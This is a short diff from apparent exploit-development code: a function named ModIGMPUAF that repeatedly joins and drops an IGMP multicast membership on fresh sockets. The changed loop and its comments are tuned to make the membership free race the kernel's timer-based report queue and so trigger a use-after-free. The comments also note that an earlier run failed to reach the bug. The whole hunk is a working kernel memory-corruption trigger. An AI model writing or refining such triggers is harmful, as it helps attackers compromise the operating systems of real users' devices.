@@ -5714,17 +5714,22 @@ NSString *ModIGMPUAF(void) {
     //    membership count or an unexpected return code.
     const int N = 400;
     int ok = 0, addFail = 0, dropFail = 0;
+    // Each cycle must use a FRESH socket for both the join and the drop: the
+    // in_multi belongs to the socket that joined, and the second run showed
+    // what happens otherwise - one join succeeded and every later one failed
+    // with EADDRINUSE on the same socket while every drop failed with
+    // EADDRNOTAVAIL on a different one, so the membership was never actually
+    // torn down and the UAF was never exercised.
     for (int i = 0; i < N; i++) {
-        r = setsockopt(fd, IPPROTO_IP, IP_ADD_MEMBERSHIP, &m, sizeof m);
+        int fc = socket(AF_INET, SOCK_DGRAM, IPPROTO_UDP);
+        if (fc < 0) { addFail++; continue; }
+        r = setsockopt(fc, IPPROTO_IP, IP_ADD_MEMBERSHIP, &m, sizeof m);
         if (r == 0) ok++; else addFail++;
-        // drop on a different socket so the in_multi is freed while this
-        // socket's reference may still be queued
-        int fd2 = socket(AF_INET, SOCK_DGRAM, IPPROTO_UDP);
-        if (fd2 >= 0) {
-            r = setsockopt(fd2, IPPROTO_IP, IP_DROP_MEMBERSHIP, &m, sizeof m);
-            if (r != 0) dropFail++;
-            close(fd2);
-        }
+        // drop immediately on the SAME socket - this is the free that races
+        // the timer-based report queue
+        r = setsockopt(fc, IPPROTO_IP, IP_DROP_MEMBERSHIP, &m, sizeof m);
+        if (r != 0) dropFail++;
+        close(fc);
         if ((i + 1) % 100 == 0) {
             NSString *l = [NSString stringWithFormat:
                            @"  [%d] ok=%d addFail=%d dropFail=%d",
